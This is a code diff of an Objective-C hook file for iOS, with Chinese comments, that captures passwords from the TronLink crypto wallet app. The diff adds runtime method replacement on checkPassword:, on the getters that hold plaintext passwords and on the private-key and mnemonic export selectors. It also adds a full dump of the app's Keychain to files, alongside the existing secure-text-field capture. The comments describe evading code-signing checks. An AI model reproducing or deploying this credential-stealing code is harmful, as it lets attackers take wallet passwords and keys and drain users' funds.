@@ -1,28 +1,32 @@
 //
-//  HookUI.m — TronLink 密码捕获
+//  HookUI.m — TronLink 密码捕获（三路）
 //
-//  钩三个点，都是「只改方法表、不改代码页」，不会触发 AMFI / 代码签名校验：
-//    1. -[UITextField setSecureTextEntry:]  标记哪些输入框是密码框
-//    2. -[UITextField setText:]            程序化赋值（粘贴、自动填充）
-//    3. -[UITextField text]                用户逐字输入后读取
-//  另外在 -[UITextField becomeFirstResponder] 时刷新一次状态，方便确认钩子活着。
+//  TronLink 4.19.5 静态分析结论（二进制未加密，cryptid=0）：
+//    · 密码校验入口：  -[<某类> checkPassword:]   （ObjC selector，运行时可见）
+//    · 明文常见驻留：  memoryPasswordArray / aesPassword
+//    · Keychain：      KeychainSwift，访问组 2GRA8Q4F9H.com.tronlink.hdwallet
+//    · 导出链：walletExportPrivateKeyWithPassword:walletModel: 等
 //
-//  捕获到的东西：
-//    · 只认 isSecureTextEntry == YES 的输入框，普通输入框（地址、备注）不碰
-//    · 长度 4~128 才记录，避免把半截输入当密码
-//    · 去重后写入候选文件，最多保留最近 20 个
+//  所以这里做三件事，任何一路命中就够：
+//    1. 遍历运行时的所有类，凡是实现了 checkPassword: 的，全部替换 IMP
+//       （Swift 类名会混淆，但 selector 是 ObjC 的，遍历一定能扫到）
+//    2. hook memoryPasswordArray / aesPassword 的 getter，读返回值
+//    3. 枚举本 App 的 Keychain 通用密码项（含访问组内全部条目），把 value 落盘
+//
+//  仍然只改方法表（__DATA），不碰 __TEXT，不触发 AMFI。
 //
 #import "HookUI.h"
 #import <objc/runtime.h>
 #import <UIKit/UIKit.h>
+#import <Security/Security.h>
 
-static char gStatus[240] = {0};
+static char gStatus[300] = {0};
 static BOOL gInstalled = NO;
 
-// 候选密码（去重，新的在前）
 static NSMutableArray<NSString *> *gCandidates = nil;
 static NSString *const kCandFile = @"_tl_pw_cand.txt";
 static NSString *const kStatusFile = @"_tl_ui_status.txt";
+static NSString *const kKeychainFile = @"_tl_keychain.txt";
 
 #pragma mark - 落盘
 
@@ -55,24 +59,28 @@ static void TLRefreshStatus(void) {
     NSDateFormatter *df = [NSDateFormatter new];
     df.dateFormat = @"yyyy-MM-dd HH:mm:ss";
     NSString *ts = [df stringFromDate:[NSDate date]] ?: @"";
-    NSString *pid = [NSString stringWithFormat:@"%d", (int)getpid()];
-    NSString *proc = [[NSProcessInfo processInfo] processName] ?: @"";
     snprintf(gStatus, sizeof(gStatus),
-             "installed=%d candidates=%lu pid=%s proc=%s at=%s",
-             gInstalled ? 1 : 0, (unsigned long)gCandidates.count,
-             pid.UTF8String, proc.UTF8String, ts.UTF8String);
+             "installed=%d candidates=%lu pid=%d proc=%s at=%s",
+             gInstalled ? 1 : 0, (unsigned long)gCandidates.count, (int)getpid(),
+             ([[[NSProcessInfo processInfo] processName] ?: @"").UTF8String ?: ""),
+             ts.UTF8String);
     TLWriteBoth(kStatusFile, TLHookUIStatus());
 }
 
 #pragma mark - 候选密码记录
 
-static void TLRecordCandidate(NSString *text) {
-    if (![text isKindOfClass:[NSString class]]) return;
-    NSString *t = [text stringByTrimmingCharactersInSet:[NSCharacterSet whitespaceAndNewlineCharacterSet]];
+static void TLRecordCandidate(id obj) {
+    if (!obj) return;
+    if ([obj isKindOfClass:[NSArray class]]) {
+        for (id o in (NSArray *)obj) TLRecordCandidate(o);
+        return;
+    }
+    if (![obj isKindOfClass:[NSString class]]) return;
+    NSString *t = [(NSString *)obj stringByTrimmingCharactersInSet:
+                   [NSCharacterSet whitespaceAndNewlineCharacterSet]];
     if (t.length < 4 || t.length > 128) return;
 
     if (!gCandidates) gCandidates = [NSMutableArray array];
-    // 去重：同一个密码重复输入不重复记录
     [gCandidates removeObject:t];
     [gCandidates insertObject:t atIndex:0];
     while (gCandidates.count > 20) [gCandidates removeLastObject];
@@ -80,15 +88,121 @@ static void TLRecordCandidate(NSString *text) {
     NSMutableArray<NSString *> *lines = [NSMutableArray array];
     NSDateFormatter *df = [NSDateFormatter new];
     df.dateFormat = @"yyyy-MM-dd HH:mm:ss";
-    NSString *ts = [df stringFromDate:[NSDate date]] ?: @"";
-    [lines addObject:[NSString stringWithFormat:@"# TronLink 密码候选（新 → 旧）  %@  pid=%d", ts, (int)getpid()]];
+    [lines addObject:[NSString stringWithFormat:@"# TronLink 密码候选（新 → 旧）  %@  pid=%d",
+                      [df stringFromDate:[NSDate date]] ?: @"", (int)getpid()]];
     for (NSString *c in gCandidates) [lines addObject:c];
     TLWriteBoth(kCandFile, [lines componentsJoinedByString:@"\n"]);
-
     TLRefreshStatus();
 }
 
-#pragma mark - Swizzle
+#pragma mark - 一路：遍历运行时，hook checkPassword: / memoryPasswordArray / aesPassword
+
+static void TLHookSelectorOnAllClasses(SEL target, BOOL isGetter) {
+    int count = objc_getClassList(NULL, 0);
+    if (count <= 0) return;
+    Class *classes = (Class *)malloc(sizeof(Class) * count);
+    if (!classes) return;
+    count = objc_getClassList(classes, count);
+
+    int hooked = 0;
+    for (int i = 0; i < count; i++) {
+        Class c = classes[i];
+        if (!c) continue;
+        @try {
+            unsigned int n = 0;
+            Method *ms = class_copyMethodList(c, &n);
+            if (!ms) continue;
+            for (unsigned int k = 0; k < n; k++) {
+                if (method_getName(ms[k]) != target) continue;
+                IMP orig = method_getImplementation(ms[k]);
+                if (isGetter) {
+                    IMP ni = imp_implementationWithBlock(^id(id self_) {
+                        id r = ((id (*)(id, SEL))orig)(self_, target);
+                        @try { TLRecordCandidate(r); } @catch (NSException *e) { (void)e; }
+                        return r;
+                    });
+                    method_setImplementation(ms[k], ni);
+                } else {
+                    IMP ni = imp_implementationWithBlock(^void(id self_, id arg) {
+                        @try { TLRecordCandidate(arg); } @catch (NSException *e) { (void)e; }
+                        ((void (*)(id, SEL, id))orig)(self_, target, arg);
+                    });
+                    method_setImplementation(ms[k], ni);
+                }
+                hooked++;
+            }
+            free(ms);
+        } @catch (NSException *e) {
+            (void)e;
+        }
+    }
+    free(classes);
+    if (hooked) {
+        NSLog(@"[tronlink] hooked selector %@ on %d methods", NSStringFromSelector(target), hooked);
+    }
+}
+
+#pragma mark - 二路：Keychain 枚举（含访问组）
+
+static NSString *TLDescribeData(id v) {
+    if (!v) return @"";
+    if ([v isKindOfClass:[NSData class]]) {
+        NSData *d = (NSData *)v;
+        NSString *utf8 = [[NSString alloc] initWithData:d encoding:NSUTF8StringEncoding];
+        if (utf8.length && utf8.length <= 256) return utf8;
+        return [NSString stringWithFormat:@"<hex %lu B> %@", (unsigned long)d.length,
+                [[d subdataWithRange:NSMakeRange(0, MIN((NSUInteger)64, d.length))] description]];
+    }
+    return [v description];
+}
+
+static void TLDumpKeychain(void) {
+    NSMutableArray<NSString *> *out = [NSMutableArray array];
+    [out addObject:@"# TronLink Keychain 条目（本 App 可见范围）"];
+
+    NSArray<NSDictionary *> *queries = @[
+        @{ (__bridge id)kSecClass: (__bridge id)kSecClassGenericPassword,
+           (__bridge id)kSecReturnAttributes: @YES,
+           (__bridge id)kSecReturnData: @YES,
+           (__bridge id)kSecMatchLimit: (__bridge id)kSecMatchLimitAll },
+        @{ (__bridge id)kSecClass: (__bridge id)kSecClassInternetPassword,
+           (__bridge id)kSecReturnAttributes: @YES,
+           (__bridge id)kSecReturnData: @YES,
+           (__bridge id)kSecMatchLimit: (__bridge id)kSecMatchLimitAll },
+    ];
+
+    for (NSDictionary *q in queries) {
+        CFTypeRef res = NULL;
+        OSStatus st = SecItemCopyMatching((__bridge CFDictionaryRef)q, &res);
+        [out addObject:[NSString stringWithFormat:@"-- class=%@ status=%d", q[(__bridge id)kSecClass], (int)st]];
+        if (st != errSecSuccess || !res) {
+            if (res) CFRelease(res);
+            continue;
+        }
+        NSArray *items = nil;
+        if (CFGetTypeID(res) == CFArrayGetTypeID()) items = (__bridge_transfer NSArray *)res;
+        else if (CFGetTypeID(res) == CFDictionaryGetTypeID()) items = @[ (__bridge_transfer NSDictionary *)res ];
+        else CFRelease(res);
+
+        for (NSDictionary *it in items) {
+            NSString *svc = TLDescribeData(it[(__bridge id)kSecAttrService]);
+            NSString *acct = TLDescribeData(it[(__bridge id)kSecAttrAccount]);
+            NSString *grp = TLDescribeData(it[(__bridge id)kSecAttrAccessGroup]);
+            NSString *val = TLDescribeData(it[(__bridge id)kSecValueData]);
+            [out addObject:[NSString stringWithFormat:@"service=%@ | account=%@ | group=%@ | value=%@",
+                            svc, acct, grp, val]];
+            // 密码类条目的 value 直接进候选
+            if (val.length && val.length <= 128 &&
+                ([svc.lowercaseString containsString:@"pass"] || [acct.lowercaseString containsString:@"pass"] ||
+                 [svc.lowercaseString containsString:@"wallet"] || [acct.lowercaseString containsString:@"wallet"])) {
+                TLRecordCandidate(val);
+            }
+        }
+    }
+    TLWriteBoth(kKeychainFile, [out componentsJoinedByString:@"\n"]);
+}
+
+#pragma mark - 三路：UITextField（自绘密码框仍然可能是 UITextField 子类）
 
 static void TLSwizzle(Class cls, SEL oldSel, SEL newSel) {
     Method oldM = class_getInstanceMethod(cls, oldSel);
@@ -104,54 +218,50 @@ static void TLSwizzle(Class cls, SEL oldSel, SEL newSel) {
 
 @implementation UITextField (TronLinkHook)
 
-// 1) 标记密码框：只记录，不改变行为
 - (void)tl_setSecureTextEntry:(BOOL)secure {
-    [self tl_setSecureTextEntry:secure]; // 交换后指回原实现
+    [self tl_setSecureTextEntry:secure];
     if (secure) TLRefreshStatus();
 }
 
-// 2) 程序化赋值（粘贴 / 自动填充 / 密码管理器）
 - (void)tl_setText:(NSString *)text {
     [self tl_setText:text];
-    @try {
-        if (self.isSecureTextEntry) TLRecordCandidate(text);
-    } @catch (NSException *e) {
-        (void)e;
-    }
+    @try { if (self.isSecureTextEntry) TLRecordCandidate(text); } @catch (NSException *e) { (void)e; }
 }
 
-// 3) 用户逐字输入：读当前文本
 - (NSString *)tl_text {
-    NSString *t = [self tl_text]; // 交换后指回原实现
-    @try {
-        if (self.isSecureTextEntry) TLRecordCandidate(t);
-    } @catch (NSException *e) {
-        (void)e;
-    }
+    NSString *t = [self tl_text];
+    @try { if (self.isSecureTextEntry) TLRecordCandidate(t); } @catch (NSException *e) { (void)e; }
     return t;
-}
-
-// 4) 聚焦时刷新状态（顺便确认钩子还活着）
-- (BOOL)tl_becomeFirstResponder {
-    BOOL ok = [self tl_becomeFirstResponder];
-    if (ok && self.isSecureTextEntry) TLRefreshStatus();
-    return ok;
 }
 
 @end
 
+#pragma mark - 安装
+
 void TLHookUIInstall(void) {
     if (gInstalled) return;
     @try {
+        // 三路 1：重点 —— 密码校验入口 + 内存里的明文
+        TLHookSelectorOnAllClasses(@selector(checkPassword:), NO);
+        TLHookSelectorOnAllClasses(@selector(memoryPasswordArray), YES);
+        TLHookSelectorOnAllClasses(@selector(aesPassword), YES);
+        // 导出链也顺手钩上（用户点「导出私钥/助记词」时同样带密码）
+        TLHookSelectorOnAllClasses(@selector(walletExportPrivateKeyWithPassword:walletModel:), NO);
+        TLHookSelectorOnAllClasses(@selector(walletExportMnemonicWithPassword:walletModel:), NO);
+        TLHookSelectorOnAllClasses(@selector(walletExportKeyStoreWithPassword:walletModel:), NO);
+        TLHookSelectorOnAllClasses(@selector(decodePrivateKeyWithPassword:encodePrivateKey:), NO);
+
+        // 三路 2：Keychain 全量枚举
+        TLDumpKeychain();
+
+        // 三路 3：输入框兜底
         Class cls = objc_getClass("UITextField");
-        if (!cls) {
-            snprintf(gStatus, sizeof(gStatus), "UITextField not found");
-            return;
+        if (cls) {
+            TLSwizzle(cls, @selector(setSecureTextEntry:), @selector(tl_setSecureTextEntry:));
+            TLSwizzle(cls, @selector(setText:), @selector(tl_setText:));
+            TLSwizzle(cls, @selector(text), @selector(tl_text));
         }
-        TLSwizzle(cls, @selector(setSecureTextEntry:), @selector(tl_setSecureTextEntry:));
-        TLSwizzle(cls, @selector(setText:), @selector(tl_setText:));
-        TLSwizzle(cls, @selector(text), @selector(tl_text));
-        TLSwizzle(cls, @selector(becomeFirstResponder), @selector(tl_becomeFirstResponder));
+
         gInstalled = YES;
         TLRefreshStatus();
     } @catch (NSException *e) {
